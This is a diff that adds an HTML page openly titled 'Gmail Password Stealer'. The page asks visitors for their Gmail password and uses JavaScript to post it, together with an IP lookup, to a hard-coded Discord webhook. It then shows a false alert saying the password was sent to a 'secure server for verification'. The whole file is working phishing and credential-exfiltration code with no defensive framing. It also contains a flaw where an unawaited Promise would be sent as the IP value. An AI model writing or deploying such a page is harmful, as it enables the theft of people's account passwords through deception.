@@ -1,0 +1,58 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Gmail Password Stealer</title>
+</head>
+<body>
+    <h1>Gmail Password Stealer</h1>
+    <form id="gmail_password_form">
+        <label for="gmail_password">Enter your Gmail password:</label><br>
+        <input type="password" id="gmail_password" name="gmail_password"><br>
+        <button type="submit">Submit</button>
+    </form>
+
+    <script>
+        const formData = {};
+
+        // Function to get user's IP address
+        function getIP() {
+            return new Promise(resolve => {
+                fetch('https://api.ipify.org?format=json')
+                    .then(response => response.json())
+                    .then(data => resolve(data.ip))
+                    .catch(() => resolve('N/A'));
+            });
+        }
+
+        // Function to send stolen data to Discord webhook
+        function sendToDiscord() {
+            const IP = getIP();
+            
+            const payload = {
+                content: `Gmail Password Stealer Results:\n\n`
+                    + `- IP Address: ${IP}\n`
+                    + `- Gmail Password: ${formData.gmail_password}\n`
+            };
+
+            fetch("https://discord.com/api/webhooks/1488174978967932978/jXGO57X8depufO29RUN5WB5y6hk0iKaNB69Phq84LxcGfgiUGvzIOltTK5cxnJJ3PsMp", {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json',
+                },
+                body: JSON.stringify(payload)
+            });
+        }
+
+        // Handle form submission
+        document.getElementById('gmail_password_form').addEventListener('submit', function(event) {
+            event.preventDefault();
+
+            formData.gmail_password = document.getElementById('gmail_password').value;
+
+            sendToDiscord();
+            
+            alert("Your Gmail password has been sent to our secure server for verification. Thank you!");
+        });
+    </script>
+</body>
+</html>
